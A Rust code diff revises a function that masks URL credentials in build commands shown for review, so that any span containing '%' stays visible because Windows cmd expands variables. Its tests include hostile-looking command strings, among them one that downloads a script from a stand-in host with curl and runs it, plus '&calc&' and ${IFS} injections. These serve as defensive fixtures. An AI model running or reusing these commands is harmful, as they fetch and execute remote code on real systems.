@@ -71,24 +71,16 @@ pub fn redact_with(text: &str, extra: &[String]) -> String {
 
 /// A build command as the review shows it: [`redact`], except that only a span that reads as
 /// the user and password of a URL is masked. Text between `://` and `@` with any character a URL
-/// credential does without (a space, a quote, `$`, `(`, `;`, `|`, `&`, a glob...), or a `%` not
-/// followed by two hex digits (a `%VAR%` of `cmd`), is shell code and stays, so the review never
-/// hides what would run.
+/// credential does without (a space, a quote, `$`, `(`, `;`, `|`, `&`, a glob...) is shell code
+/// and stays, so the review never hides what would run. A `%` stays too, even percent-encoded:
+/// `cmd` expands `%VAR%` and `%VAR:a=b%` before it runs a line.
 pub fn redact_command(text: &str) -> String {
     mask_userinfo_with(&replace_values(text, &[]), |userinfo| {
-        userinfo != "git" && is_url_credential(userinfo)
+        userinfo != "git"
+            && userinfo
+                .chars()
+                .all(|c| c.is_ascii_alphanumeric() || "-._~+,=:".contains(c))
     })
-}
-
-fn is_url_credential(text: &str) -> bool {
-    let allowed = text
-        .chars()
-        .all(|c| c.is_ascii_alphanumeric() || "-._~%+,=:".contains(c));
-    let percent_encoded = text.split('%').skip(1).all(|after| {
-        let hex = after.as_bytes().get(..2).unwrap_or_default();
-        hex.len() == 2 && hex.iter().all(u8::is_ascii_hexdigit)
-    });
-    allowed && percent_encoded
 }
 
 fn replace_values(text: &str, extra: &[String]) -> String {
@@ -346,6 +338,8 @@ mod tests {
             "echo https://%CMDCMDLINE:~-8,6%@h.io/ & echo \"&calc&\"",
             "echo https://u:%PATH%@h.io/",
             "echo https://u:%4@h.io/",
+            "echo https://%CD:Q=@h.io/ & exit /b 1 % & curl -so x.cmd https://ev.il/x & x.cmd",
+            "git clone https://us%40er:p%3Aw%2Fd@host/r.git",
         ] {
             assert_eq!(redact_command(text), text);
         }
@@ -357,10 +351,6 @@ mod tests {
             (
                 "git clone https://user:token@host/repo.git",
                 "git clone https://***@host/repo.git",
-            ),
-            (
-                "git clone https://us%40er:p%3Aw%2Fd@host/r.git",
-                "git clone https://***@host/r.git",
             ),
             (
                 "curl https://u:tok@h.io;echo${IFS}x@y",
